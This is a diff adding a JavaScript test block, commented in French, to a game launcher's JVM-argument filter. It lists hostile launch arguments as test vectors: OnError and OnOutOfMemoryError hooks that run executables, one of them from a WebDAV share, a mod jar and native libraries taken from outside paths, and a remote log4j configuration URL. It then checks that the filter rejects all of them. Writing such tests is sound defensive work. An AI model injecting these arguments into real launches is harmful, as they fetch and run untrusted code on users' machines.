@@ -243,5 +243,29 @@ console.log("\n=== Le profil : meme regle, sauf la ou la valeur decide ===");
      "sans dossier de reference, on refuse plutot que d'admettre");
 }
 
+console.log("\n=== Revue du 06/12/2026 : commandes et chargements hors agent ===");
+{
+  /* Aucun de ceux-ci n'etait bloque. Les deux premiers font lancer une
+     commande par la JVM ; les suivants chargent du code ou des natifs pris
+     ailleurs que dans les fichiers verifies. */
+  const vecteurs = [
+    "-XX:OnOutOfMemoryError=calc.exe",
+    "-XX:OnError=\\\\hote@SSL\\DavWWWRoot\\x.exe",
+    "-Dfabric.addMods=\\\\hote\\partage\\evil.jar",
+    "-Dorg.lwjgl.librarypath=C:\\evil",
+    "-Dlog4j.configurationFile=http://hote/l.xml",
+  ];
+  const r = screenJvmArgs(vecteurs);
+  ok(r.kept.length === 0, "aucun n'est conserve cote joueur : " + r.kept.join(" "));
+  const p = screenProfileJvmArgs(vecteurs, "/cp.jar", "/nat");
+  ok(p.kept.length === 0, "ni cote profil : " + p.kept.join(" "));
+
+  /* Liste BLANCHE cote joueur : une option HotSpot que personne n'a pensee
+     a interdire ne passe pas pour autant si elle porte un chemin. */
+  const inconnues = ["-XX:ErrorFile=C:\\x.log", "-Dquelconque=C:\\x", "-Xlog:gc:file=x", "--illegal-access=permit"];
+  const u = screenJvmArgs(inconnues);
+  ok(u.kept.length === 0, "formes inconnues ou porteuses de chemin refusees : " + u.kept.join(" "));
+}
+
 console.log("\n" + (fails ? fails + " test(s) en echec" : "Tous les tests passent"));
 process.exitCode = fails ? 1 : 0;
